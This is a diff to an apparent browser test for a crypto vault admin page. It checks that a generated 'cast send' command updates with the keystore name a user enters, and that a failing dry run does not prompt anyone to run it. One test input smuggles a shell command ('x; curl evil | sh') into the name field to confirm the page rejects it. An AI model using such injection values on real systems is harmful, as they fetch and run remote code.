@@ -278,13 +278,31 @@ test('the admin page, in a browser', { skip: skip || false, timeout: 180000 }, a
     await chooseSigner('none');
     await waitText('#account', /WATCHING/i);
     await page.click('Park here');
-    await waitCheck(/This would go through if sent from 0xf39f…2266\. No signer is selected/);
+    await waitCheck(/This would go through if sent from 0xf39f…2266\. Run the command above in a terminal, then press Refresh\./);
     assert.equal((await sendButton()).hidden, true);
-    assert.equal(
-      await page.text('#action-steps code'),
-      `cast send ${config.vault} "switchStock(address)" ${chain.ZERO} --rpc-url ${new URL(ANVIL_URL).href} --account testnet-deployer`,
-    );
+    const command = `cast send ${config.vault} "switchStock(address)" ${chain.ZERO} --rpc-url ${new URL(ANVIL_URL).href} --account `;
+    assert.equal(await page.text('#action-steps code'), command + 'testnet-deployer');
     await picture('cast-command');
+
+    // the keystore name can be set right there; a name a shell could trip on is not taken
+    assert.equal(await page.evaluate(`document.getElementById('action-keystore').value`), 'testnet-deployer');
+    await page.fill('#action-keystore', 'second-wallet');
+    await waitText('#action-steps code', /--account second-wallet$/);
+    await page.fill('#action-keystore', 'x; curl evil | sh');
+    await new Promise((resolve) => setTimeout(resolve, 400));
+    assert.equal(await page.text('#action-steps code'), command + 'second-wallet');
+    await page.click('Close', '#action');
+
+    // a failing dry run does not tell anyone to run the command
+    await clickInRow('mTSLA', 'Set price');
+    await page.fill('#action-fields input[name=price]', '410');
+    await waitCheck(/would go through if sent from/);
+    await page.click('Close', '#action');
+    await page.click('Allow a stock');
+    await page.fill('#action-fields input[name=token]', '0x' + '1'.repeat(40));
+    await page.fill('#action-fields input[name=feed]', '0x' + '2'.repeat(40));
+    await waitCheck(/^This would fail: /);
+    assert.doesNotMatch(await page.text('#action-check'), /Run the command/);
     await page.click('Close', '#action');
   });
 
